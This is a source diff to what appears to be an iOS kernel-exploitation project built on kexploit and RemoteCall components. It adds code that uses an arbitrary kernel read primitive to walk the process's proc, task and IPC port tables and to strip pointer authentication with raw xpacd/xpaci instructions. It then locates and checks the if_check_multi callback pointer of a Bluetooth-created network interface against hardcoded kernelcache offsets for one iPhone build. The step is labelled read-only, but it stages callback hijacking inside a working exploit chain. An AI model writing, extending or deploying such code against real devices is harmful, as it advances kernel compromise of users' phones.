@@ -4,6 +4,7 @@
 #import "../TaskRop/RemoteCall.h"
 #import "../kexploit/CNDLabKernelProvider.h"
 #import "../kexploit/kexploit_opa334.h"
+#import "../kexploit/kutils.h"
 #import "../kexploit/offsets.h"
 
 #import <CoreBluetooth/CoreBluetooth.h>
@@ -13,6 +14,7 @@
 #include <dlfcn.h>
 #include <mach/mach.h>
 #include <mach/vm_param.h>
+#include <mach-o/loader.h>
 #include <stdint.h>
 #include <stdlib.h>
 #include <sys/mman.h>
@@ -859,6 +861,27 @@ void CNDPhysicalBluetoothIOUserEthernetBrokerProbeRun(
 #define CND_BT_SELECTOR_CLEANUP_POLLS 60U
 #define CND_BT_SELECTOR_POLL_US 50000U
 
+enum {
+    CNDPhysicalBluetoothSelectorIOMachPortObjectOffset = 0x20,
+    CNDPhysicalBluetoothSelectorInterfaceIfnetOffset = 0x90,
+    CNDPhysicalBluetoothSelectorLegacyIfOutputOffset = 0x238,
+    CNDPhysicalBluetoothSelectorIfnetCheckMultiOffset = 0x2a8,
+    CNDPhysicalBluetoothSelectorIfnetProtoHashCountOffset = 0x2b0,
+    CNDPhysicalBluetoothSelectorIfnetProtoHashOffset = 0x2b8,
+};
+
+#define CND_BT_SELECTOR_OBJECT_MIN UINT64_C(0xffffffdc00000000)
+#define CND_BT_SELECTOR_OBJECT_MAX UINT64_C(0xfffffffbffffffff)
+#define CND_BT_SELECTOR_VIRTUAL_MIN UINT64_C(0xfffffe0000000000)
+#define CND_BT_SELECTOR_VIRTUAL_MAX UINT64_C(0xfffffffffffffff8)
+
+/* Exact iPhone17,2 / 23A341 static derived from the pinned kernelcache.
+ * The first instruction is the independently matched `bti c` entry. */
+static const uint64_t CNDPhysicalBluetoothSelectorStaticEtherCheckMulti =
+    UINT64_C(0xfffffff00849044c);
+static const uint32_t CNDPhysicalBluetoothSelectorExpectedBTIC =
+    UINT32_C(0xd503245f);
+
 static void CNDPhysicalBluetoothSelectorPersist(
     NSMutableDictionary<NSString *, id> *report)
 {
@@ -977,6 +1000,424 @@ CNDPhysicalBluetoothSelectorNewPrefixedInterfaces(
     return result;
 }
 
+static BOOL CNDPhysicalBluetoothSelectorKernelObject(uint64_t value)
+{
+    return value >= CND_BT_SELECTOR_OBJECT_MIN &&
+        value <= CND_BT_SELECTOR_OBJECT_MAX &&
+        (value & UINT64_C(0x7)) == 0;
+}
+
+static BOOL CNDPhysicalBluetoothSelectorVirtualAddress(uint64_t value)
+{
+    return value >= CND_BT_SELECTOR_VIRTUAL_MIN &&
+        value < CND_BT_SELECTOR_VIRTUAL_MAX &&
+        (value & UINT64_C(0x3)) == 0;
+}
+
+__attribute__((naked))
+static uint64_t CNDPhysicalBluetoothSelectorStripDataPointer(uint64_t value)
+{
+    __asm__ volatile(".long 0xdac147e0"); /* xpacd x0 */
+    __asm__ volatile("ret");
+}
+
+__attribute__((naked))
+static uint64_t CNDPhysicalBluetoothSelectorStripInstructionPointer(
+    uint64_t value)
+{
+    __asm__ volatile(".long 0xdac143e0"); /* xpaci x0 */
+    __asm__ volatile("ret");
+}
+
+static BOOL CNDPhysicalBluetoothSelectorReadChecked(
+    uint64_t address, void *buffer, size_t size,
+    NSUInteger *attemptCount, NSUInteger *successCount)
+{
+    if (attemptCount) (*attemptCount)++;
+    BOOL success = kexploit_krw_read_checked(address, buffer, size);
+    if (success && successCount) (*successCount)++;
+    return success;
+}
+
+static BOOL CNDPhysicalBluetoothSelectorReadU64Checked(
+    uint64_t address, uint64_t *valueOut,
+    NSUInteger *attemptCount, NSUInteger *successCount)
+{
+    if (!valueOut) return NO;
+    *valueOut = 0;
+    return CNDPhysicalBluetoothSelectorReadChecked(
+        address, valueOut, sizeof(*valueOut),
+        attemptCount, successCount);
+}
+
+static uint64_t CNDPhysicalBluetoothSelectorDecodeSMRPointer(uint64_t raw)
+{
+    uint64_t value = CNDPhysicalBluetoothSelectorStripDataPointer(raw);
+    if (t1sz_boot == 0 || t1sz_boot >= 62) return 0;
+    uint64_t bits = smr_base << (62 - t1sz_boot);
+    if ((value & bits) == 0) {
+        return (value & (UINT64_C(0xffffffffffffc000) & ~bits)) | bits;
+    }
+    return value & UINT64_C(0xffffffffffffffe0);
+}
+
+static io_service_t CNDPhysicalBluetoothSelectorCopyExactInterfaceService(
+    uint64_t expectedRegistryID, NSString *expectedBSDName,
+    NSMutableDictionary<NSString *, id> *report)
+{
+    CFMutableDictionaryRef matching =
+        IOServiceMatching("IOUserEthernetInterface");
+    io_iterator_t iterator = IO_OBJECT_NULL;
+    kern_return_t matchingResult = matching
+        ? IOServiceGetMatchingServices(MACH_PORT_NULL, matching, &iterator)
+        : KERN_RESOURCE_SHORTAGE;
+    report[@"createdInterfaceObservationMatchingResult"] = @(
+        matchingResult);
+    if (matchingResult != KERN_SUCCESS || !MACH_PORT_VALID(iterator)) {
+        return IO_OBJECT_NULL;
+    }
+
+    io_service_t selected = IO_OBJECT_NULL;
+    NSUInteger visited = 0;
+    NSUInteger exactMatches = 0;
+    for (;;) {
+        io_service_t service = IOIteratorNext(iterator);
+        if (!MACH_PORT_VALID(service)) break;
+        visited++;
+        uint64_t registryID = 0;
+        kern_return_t registryResult =
+            IORegistryEntryGetRegistryEntryID(service, &registryID);
+        CFTypeRef bsdNameValue = IORegistryEntryCreateCFProperty(
+            service, CFSTR("BSD Name"), kCFAllocatorDefault, 0);
+        NSString *bsdName = bsdNameValue &&
+            CFGetTypeID(bsdNameValue) == CFStringGetTypeID()
+            ? (__bridge NSString *)bsdNameValue : nil;
+        BOOL exact = registryResult == KERN_SUCCESS &&
+            registryID == expectedRegistryID && expectedBSDName.length > 0 &&
+            [bsdName isEqualToString:expectedBSDName];
+        if (exact) {
+            exactMatches++;
+            if (!MACH_PORT_VALID(selected)) {
+                selected = service;
+            } else {
+                (void)IOObjectRelease(service);
+            }
+        } else {
+            (void)IOObjectRelease(service);
+        }
+        if (bsdNameValue) CFRelease(bsdNameValue);
+    }
+    (void)IOObjectRelease(iterator);
+
+    report[@"createdInterfaceObservationServicesVisited"] = @(visited);
+    report[@"createdInterfaceObservationExactServiceMatches"] = @(
+        exactMatches);
+    if (exactMatches != 1 && MACH_PORT_VALID(selected)) {
+        (void)IOObjectRelease(selected);
+        selected = IO_OBJECT_NULL;
+    }
+    report[@"createdInterfaceObservationServiceMatched"] = @(
+        MACH_PORT_VALID(selected));
+    report[@"createdInterfaceObservationServiceName"] = @(
+        MACH_PORT_VALID(selected) ? selected : 0);
+    return selected;
+}
+
+static BOOL CNDPhysicalBluetoothSelectorObserveStockCallback(
+    io_service_t interfaceService, pid_t callerPID,
+    NSMutableDictionary<NSString *, id> *report)
+{
+    NSUInteger readAttempts = 0;
+    NSUInteger readSuccesses = 0;
+    offsets_init();
+
+    BOOL offsetsExact =
+        off_proc_p_proc_ro == 0x18 && off_proc_p_pid == 0x60 &&
+        off_proc_ro_pr_task == 0x8 && off_task_itk_space == 0x310 &&
+        off_ipc_space_is_table == 0x48 &&
+        off_ipc_entry_ie_object == 0 &&
+        off_ipc_port_ip_kobject == 0x50 && sizeof_ipc_entry == 0x18;
+    report[@"createdInterfaceObservationOffsetsExact"] = @(offsetsExact);
+    report[@"createdInterfaceObservationTaskItkSpaceOffset"] = @(
+        off_task_itk_space);
+    report[@"createdInterfaceObservationIPCSpaceTableOffset"] = @(
+        off_ipc_space_is_table);
+    report[@"createdInterfaceObservationIPCPortKobjectOffset"] = @(
+        off_ipc_port_ip_kobject);
+    report[@"createdInterfaceObservationIPCEntrySize"] = @(
+        sizeof_ipc_entry);
+
+    struct mach_header_64 kernelHeader = {0};
+    BOOL kernelHeaderRead = offsetsExact &&
+        CNDPhysicalBluetoothSelectorReadChecked(
+            g_kernel_base, &kernelHeader, sizeof(kernelHeader),
+            &readAttempts, &readSuccesses);
+    BOOL kernelHeaderExact = kernelHeaderRead &&
+        kernelHeader.magic == MH_MAGIC_64 &&
+        kernelHeader.filetype == MH_FILESET;
+    report[@"createdInterfaceObservationKernelHeaderRead"] = @(
+        kernelHeaderRead);
+    report[@"createdInterfaceObservationKernelHeaderMagic"] = @(
+        kernelHeader.magic);
+    report[@"createdInterfaceObservationKernelHeaderFiletype"] = @(
+        kernelHeader.filetype);
+    report[@"createdInterfaceObservationKernelHeaderExact"] = @(
+        kernelHeaderExact);
+
+    uint64_t selfProc = proc_self();
+    uint64_t selfTask = task_self();
+    uint32_t observedPID = 0;
+    uint64_t procRORaw = 0;
+    uint64_t procRO = 0;
+    uint64_t procTaskRaw = 0;
+    uint64_t procTask = 0;
+    BOOL selfObjectsPlausible =
+        CNDPhysicalBluetoothSelectorKernelObject(selfProc) &&
+        CNDPhysicalBluetoothSelectorKernelObject(selfTask);
+    BOOL selfIdentityRead = selfObjectsPlausible &&
+        CNDPhysicalBluetoothSelectorReadChecked(
+            selfProc + off_proc_p_pid, &observedPID, sizeof(observedPID),
+            &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            selfProc + off_proc_p_proc_ro, &procRORaw,
+            &readAttempts, &readSuccesses);
+    if (selfIdentityRead) {
+        procRO = CNDPhysicalBluetoothSelectorStripDataPointer(procRORaw);
+        selfIdentityRead =
+            CNDPhysicalBluetoothSelectorKernelObject(procRO) &&
+            CNDPhysicalBluetoothSelectorReadU64Checked(
+                procRO + off_proc_ro_pr_task, &procTaskRaw,
+                &readAttempts, &readSuccesses);
+    }
+    if (selfIdentityRead) {
+        procTask = CNDPhysicalBluetoothSelectorStripDataPointer(procTaskRaw);
+    }
+    BOOL selfIdentityExact = selfIdentityRead &&
+        observedPID == (uint32_t)callerPID && procTask == selfTask;
+    report[@"createdInterfaceObservationSelfProc"] =
+        CNDPhysicalBluetoothBrokerHex(selfProc);
+    report[@"createdInterfaceObservationSelfTask"] =
+        CNDPhysicalBluetoothBrokerHex(selfTask);
+    report[@"createdInterfaceObservationProcTask"] =
+        CNDPhysicalBluetoothBrokerHex(procTask);
+    report[@"createdInterfaceObservationPID"] = @(observedPID);
+    report[@"createdInterfaceObservationProcessIdentityExact"] = @(
+        selfIdentityExact);
+
+    uint64_t spaceRaw = 0;
+    uint64_t space = 0;
+    uint64_t tableRaw = 0;
+    uint64_t table = 0;
+    uint64_t ipcEntry = 0;
+    uint64_t portObjectRaw = 0;
+    uint64_t portObject = 0;
+    uint64_t portKobjectRaw = 0;
+    uint64_t portKobject = 0;
+    BOOL ipcResolved = selfIdentityExact && MACH_PORT_VALID(interfaceService) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            selfTask + off_task_itk_space, &spaceRaw,
+            &readAttempts, &readSuccesses);
+    if (ipcResolved) {
+        space = CNDPhysicalBluetoothSelectorStripDataPointer(spaceRaw);
+        ipcResolved = CNDPhysicalBluetoothSelectorKernelObject(space) &&
+            CNDPhysicalBluetoothSelectorReadU64Checked(
+                space + off_ipc_space_is_table, &tableRaw,
+                &readAttempts, &readSuccesses);
+    }
+    if (ipcResolved) {
+        table = CNDPhysicalBluetoothSelectorDecodeSMRPointer(tableRaw);
+        uint64_t entryIndex = ((uint64_t)interfaceService) >> 8;
+        ipcResolved = CNDPhysicalBluetoothSelectorKernelObject(table) &&
+            entryIndex <= (UINT64_MAX - table) / sizeof_ipc_entry;
+        if (ipcResolved) {
+            ipcEntry = table + entryIndex * sizeof_ipc_entry;
+            ipcResolved = CNDPhysicalBluetoothSelectorKernelObject(ipcEntry) &&
+                CNDPhysicalBluetoothSelectorReadU64Checked(
+                    ipcEntry + off_ipc_entry_ie_object, &portObjectRaw,
+                    &readAttempts, &readSuccesses);
+        }
+    }
+    if (ipcResolved) {
+        portObject = CNDPhysicalBluetoothSelectorStripDataPointer(
+            portObjectRaw);
+        ipcResolved = CNDPhysicalBluetoothSelectorKernelObject(portObject) &&
+            CNDPhysicalBluetoothSelectorReadU64Checked(
+                portObject + off_ipc_port_ip_kobject, &portKobjectRaw,
+                &readAttempts, &readSuccesses);
+    }
+    if (ipcResolved) {
+        portKobject = CNDPhysicalBluetoothSelectorStripDataPointer(
+            portKobjectRaw);
+        ipcResolved = CNDPhysicalBluetoothSelectorKernelObject(portKobject);
+    }
+    report[@"createdInterfaceObservationIPCSpace"] =
+        CNDPhysicalBluetoothBrokerHex(space);
+    report[@"createdInterfaceObservationIPCTable"] =
+        CNDPhysicalBluetoothBrokerHex(table);
+    report[@"createdInterfaceObservationIPCEntry"] =
+        CNDPhysicalBluetoothBrokerHex(ipcEntry);
+    report[@"createdInterfaceObservationPortObject"] =
+        CNDPhysicalBluetoothBrokerHex(portObject);
+    report[@"createdInterfaceObservationPortKobject"] =
+        CNDPhysicalBluetoothBrokerHex(portKobject);
+    report[@"createdInterfaceObservationIPCResolved"] = @(ipcResolved);
+
+    uint64_t wrappedObjectRaw = 0;
+    uint64_t wrappedObject = 0;
+    uint64_t interfaceObject = 0;
+    uint64_t backingIfnetRaw = 0;
+    uint64_t backingIfnet = 0;
+    NSString *resolutionPath = @"unresolved";
+    BOOL wrapperRead = ipcResolved &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            portKobject + CNDPhysicalBluetoothSelectorIOMachPortObjectOffset,
+            &wrappedObjectRaw, &readAttempts, &readSuccesses);
+    if (wrapperRead) {
+        wrappedObject = CNDPhysicalBluetoothSelectorStripDataPointer(
+            wrappedObjectRaw);
+        if (CNDPhysicalBluetoothSelectorKernelObject(wrappedObject) &&
+            CNDPhysicalBluetoothSelectorReadU64Checked(
+                wrappedObject +
+                    CNDPhysicalBluetoothSelectorInterfaceIfnetOffset,
+                &backingIfnetRaw, &readAttempts, &readSuccesses)) {
+            backingIfnet = CNDPhysicalBluetoothSelectorStripDataPointer(
+                backingIfnetRaw);
+            if (CNDPhysicalBluetoothSelectorKernelObject(backingIfnet)) {
+                interfaceObject = wrappedObject;
+                resolutionPath = @"iomachport-wrapper+0x20";
+            }
+        }
+    }
+    if (!CNDPhysicalBluetoothSelectorKernelObject(interfaceObject) &&
+        ipcResolved &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            portKobject + CNDPhysicalBluetoothSelectorInterfaceIfnetOffset,
+            &backingIfnetRaw, &readAttempts, &readSuccesses)) {
+        backingIfnet = CNDPhysicalBluetoothSelectorStripDataPointer(
+            backingIfnetRaw);
+        if (CNDPhysicalBluetoothSelectorKernelObject(backingIfnet)) {
+            interfaceObject = portKobject;
+            resolutionPath = @"direct-kobject";
+        }
+    }
+    BOOL interfaceObjectResolved =
+        CNDPhysicalBluetoothSelectorKernelObject(interfaceObject) &&
+        CNDPhysicalBluetoothSelectorKernelObject(backingIfnet);
+    report[@"createdInterfaceObservationKernelObject"] =
+        CNDPhysicalBluetoothBrokerHex(interfaceObject);
+    report[@"createdInterfaceObservationKernelObjectPath"] = resolutionPath;
+    report[@"createdInterfaceObservationBackingIfnetRaw"] =
+        CNDPhysicalBluetoothBrokerHex(backingIfnetRaw);
+    report[@"createdInterfaceObservationBackingIfnet"] =
+        CNDPhysicalBluetoothBrokerHex(backingIfnet);
+    report[@"createdInterfaceObservationKernelObjectResolved"] = @(
+        interfaceObjectResolved);
+
+    uint64_t checkMultiRaw = 0;
+    uint64_t legacyIfOutputRaw = 0;
+    uint64_t protoHashCount = 0;
+    uint64_t protoHashRaw = 0;
+    BOOL callbackFieldsRead = interfaceObjectResolved &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            backingIfnet +
+                CNDPhysicalBluetoothSelectorIfnetCheckMultiOffset,
+            &checkMultiRaw, &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            backingIfnet +
+                CNDPhysicalBluetoothSelectorLegacyIfOutputOffset,
+            &legacyIfOutputRaw, &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            backingIfnet +
+                CNDPhysicalBluetoothSelectorIfnetProtoHashCountOffset,
+            &protoHashCount, &readAttempts, &readSuccesses) &&
+        CNDPhysicalBluetoothSelectorReadU64Checked(
+            backingIfnet +
+                CNDPhysicalBluetoothSelectorIfnetProtoHashOffset,
+            &protoHashRaw, &readAttempts, &readSuccesses);
+    uint64_t checkMultiTarget = checkMultiRaw
+        ? CNDPhysicalBluetoothSelectorStripInstructionPointer(checkMultiRaw)
+        : 0;
+    uint64_t expectedTarget =
+        CNDPhysicalBluetoothSelectorStaticEtherCheckMulti + g_kernel_slide;
+    uint32_t expectedEntryInstruction = 0;
+    BOOL expectedEntryRead = kernelHeaderExact &&
+        CNDPhysicalBluetoothSelectorReadChecked(
+            expectedTarget, &expectedEntryInstruction,
+            sizeof(expectedEntryInstruction),
+            &readAttempts, &readSuccesses);
+    BOOL expectedEntryExact = expectedEntryRead &&
+        expectedEntryInstruction ==
+            CNDPhysicalBluetoothSelectorExpectedBTIC;
+    BOOL looksPACEncoded = callbackFieldsRead && checkMultiRaw != 0 &&
+        checkMultiRaw != checkMultiTarget &&
+        CNDPhysicalBluetoothSelectorVirtualAddress(checkMultiTarget);
+    BOOL targetExact = callbackFieldsRead &&
+        checkMultiTarget == expectedTarget;
+    BOOL stockCallbackObserved = offsetsExact && kernelHeaderExact &&
+        selfIdentityExact && ipcResolved && interfaceObjectResolved &&
+        callbackFieldsRead && expectedEntryExact && looksPACEncoded &&
+        targetExact;
+    report[@"createdInterfaceObservationCheckMultiOffset"] = @(
+        CNDPhysicalBluetoothSelectorIfnetCheckMultiOffset);
+    report[@"createdInterfaceObservationLegacyWrongOffset"] = @(
+        CNDPhysicalBluetoothSelectorLegacyIfOutputOffset);
+    report[@"createdInterfaceObservationCheckMultiField"] =
+        CNDPhysicalBluetoothBrokerHex(
+            backingIfnet +
+                CNDPhysicalBluetoothSelectorIfnetCheckMultiOffset);
+    report[@"createdInterfaceObservationCheckMultiRaw"] =
+        CNDPhysicalBluetoothBrokerHex(checkMultiRaw);
+    report[@"createdInterfaceObservationCheckMultiTarget"] =
+        CNDPhysicalBluetoothBrokerHex(checkMultiTarget);
+    report[@"createdInterfaceObservationExpectedStockTarget"] =
+        CNDPhysicalBluetoothBrokerHex(expectedTarget);
+    report[@"createdInterfaceObservationExpectedEntryInstruction"] =
+        CNDPhysicalBluetoothBrokerHex(expectedEntryInstruction);
+    report[@"createdInterfaceObservationExpectedEntryExact"] = @(
+        expectedEntryExact);
+    report[@"createdInterfaceObservationLegacyIfOutputRaw"] =
+        CNDPhysicalBluetoothBrokerHex(legacyIfOutputRaw);
+    report[@"createdInterfaceObservationProtoHashCount"] =
+        CNDPhysicalBluetoothBrokerHex(protoHashCount);
+    report[@"createdInterfaceObservationProtoHashRaw"] =
+        CNDPhysicalBluetoothBrokerHex(protoHashRaw);
+    report[@"createdInterfaceObservationCallbackFieldsRead"] = @(
+        callbackFieldsRead);
+    report[@"createdInterfaceObservationCheckMultiLooksPACEncoded"] = @(
+        looksPACEncoded);
+    report[@"createdInterfaceObservationCheckMultiTargetExact"] = @(
+        targetExact);
+    report[@"createdInterfaceObservationStockCallbackObserved"] = @(
+        stockCallbackObserved);
+    report[@"createdInterfaceObservationCheckedReadAttempts"] = @(
+        readAttempts);
+    report[@"createdInterfaceObservationCheckedReadSuccesses"] = @(
+        readSuccesses);
+    return stockCallbackObserved;
+}
+
+static BOOL CNDPhysicalBluetoothSelectorObserveCreatedInterfaceCallback(
+    uint64_t expectedRegistryID, NSString *expectedBSDName, pid_t callerPID,
+    NSMutableDictionary<NSString *, id> *report)
+{
+    report[@"createdInterfaceObservationAttempted"] = @YES;
+    io_service_t service =
+        CNDPhysicalBluetoothSelectorCopyExactInterfaceService(
+            expectedRegistryID, expectedBSDName, report);
+    BOOL observed = MACH_PORT_VALID(service) &&
+        CNDPhysicalBluetoothSelectorObserveStockCallback(
+            service, callerPID, report);
+    kern_return_t releaseResult = MACH_PORT_VALID(service)
+        ? IOObjectRelease(service) : KERN_SUCCESS;
+    report[@"createdInterfaceObservationServiceReleaseResult"] = @(
+        releaseResult);
+    report[@"createdInterfaceObservationServiceReleased"] = @(
+        releaseResult == KERN_SUCCESS);
+    report[@"createdInterfaceStockCheckMultiObserved"] = @(
+        observed && releaseResult == KERN_SUCCESS);
+    return observed && releaseResult == KERN_SUCCESS;
+}
+
 static BOOL CNDPhysicalBluetoothSelectorAuthorizationGate(
     NSMutableDictionary<NSString *, id> *report)
 {
@@ -1045,10 +1486,10 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     NSData *macData = [NSData dataWithBytes:mac length:sizeof(mac)];
     NSMutableDictionary<NSString *, id> *report = [@{
         @"schema": @CND_BT_SELECTOR_SCHEMA,
-        @"schemaVersion": @4,
+        @"schemaVersion": @5,
         @"evidenceClass": @"implemented",
         @"claimScope":
-            @"bounded bluetoothd target-resident IOUserEthernet selector-0 interface creation and connection-close teardown only",
+            @"bounded bluetoothd target-resident IOUserEthernet selector-0 interface creation, read-only stock if_check_multi observation, and connection-close teardown only",
         @"productType": CNDPhysicalBluetoothBrokerSysctlString("hw.machine"),
         @"productBuildVersion": CNDPhysicalBluetoothBrokerSysctlString(
             "kern.osversion"),
@@ -1077,12 +1518,16 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
         @"radioToggleRequested": @NO,
         @"connectionExportAttempted": @NO,
         @"targetTaskControlRequired": @NO,
-        @"kernelReadUsedDirectlyByProbe": @NO,
+        @"kernelReadUsedDirectlyByProbe": @YES,
+        @"kernelReadAPI": @"kexploit_krw_read_checked",
         @"kernelWriteUsedDirectlyByProbe": @NO,
         @"kernelReadWriteUsedByRemoteCall": @YES,
         @"kernelCallUsed": @NO,
         @"kcall1Used": @NO,
         @"callbackTriggerAttempted": @NO,
+        @"callbackFieldReadOnly": @YES,
+        @"callbackFieldWriteAttempted": @NO,
+        @"callbackInvocationAttempted": @NO,
         @"ioctlAttempted": @NO,
         @"gotMutationAttempted": @NO,
         @"providerUsed": @NO,
@@ -1504,6 +1949,12 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     report[@"interfaceCreationObserved"] = @(interfaceCreated);
     failureStage = @"interface-creation-observation";
     if (!interfaceCreated) goto cleanup;
+
+    BOOL stockCallbackObserved =
+        CNDPhysicalBluetoothSelectorObserveCreatedInterfaceCallback(
+            controllerCookie, createdBSDName, callerPID, report);
+    failureStage = @"stock-callback-observation";
+    if (!stockCallbackObserved) goto cleanup;
     failureStage = @"cleanup";
 
 cleanup: {
@@ -1592,21 +2043,30 @@ cleanup: {
                 CNDPhysicalBluetoothBrokerHex(0)] &&
             [report[@"selectorStackArgumentABIVerified"] boolValue] &&
             [report[@"interfaceCreationObserved"] boolValue];
+        BOOL callbackObservationCleanupComplete =
+            ![report[@"createdInterfaceObservationAttempted"] boolValue] ||
+            [report[@"createdInterfaceObservationServiceReleased"] boolValue];
+        report[@"createdInterfaceObservationCleanupComplete"] = @(
+            callbackObservationCleanupComplete);
         BOOL cleanupComplete =
             connectionServiceRelease == KERN_SUCCESS &&
             connectionClose == KERN_SUCCESS && interfaceRemovalVerified &&
             serviceRelease == KERN_SUCCESS && scratchUnmap == 0 &&
             destroyResult == 0 && remoteSessionClosed &&
-            getpid() == callerPID;
-        BOOL success = effectProved && cleanupComplete;
+            callbackObservationCleanupComplete && getpid() == callerPID;
+        BOOL lifecycleProved = effectProved && cleanupComplete;
+        BOOL stockCallbackProved = lifecycleProved &&
+            [report[@"createdInterfaceStockCheckMultiObserved"] boolValue];
         report[@"selectorZeroInterfaceCreationProved"] = @(effectProved);
         report[@"cleanupComplete"] = @(cleanupComplete);
         report[@"bluetoothIOUserEthernetSelectorZeroLifecycleProved"] = @(
-            success);
-        if (success) {
+            lifecycleProved);
+        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackLifecycleProved"] = @(
+            stockCallbackProved);
+        if (stockCallbackProved) {
             report[@"evidenceClass"] = @"physical-proved";
             report[@"result"] =
-                @"physical-bluetooth-iouserethernet-selector-zero-lifecycle-proved";
+                @"physical-bluetooth-iouserethernet-selector-zero-stock-callback-lifecycle-proved";
             report[@"failureStage"] = @"";
         } else {
             report[@"evidenceClass"] = @"physical-negative";
@@ -1614,6 +2074,11 @@ cleanup: {
                 report[@"result"] = cleanupComplete
                     ? @"failed-remotecall-bootstrap-liveness"
                     : @"failed-remotecall-bootstrap-liveness-cleanup";
+            } else if (lifecycleProved &&
+                ![report[@"createdInterfaceStockCheckMultiObserved"]
+                    boolValue]) {
+                report[@"result"] =
+                    @"failed-bluetooth-iouserethernet-stock-callback-observation";
             } else {
                 report[@"result"] = cleanupComplete
                     ? @"failed-bluetooth-iouserethernet-selector-zero"
@@ -1655,7 +2120,7 @@ void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
             &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
         NSDictionary *report = @{
             @"schema": @CND_BT_SELECTOR_SCHEMA,
-            @"schemaVersion": @4,
+            @"schemaVersion": @5,
             @"evidenceClass": @"not-run",
             @"result": @"refused-already-running",
         };
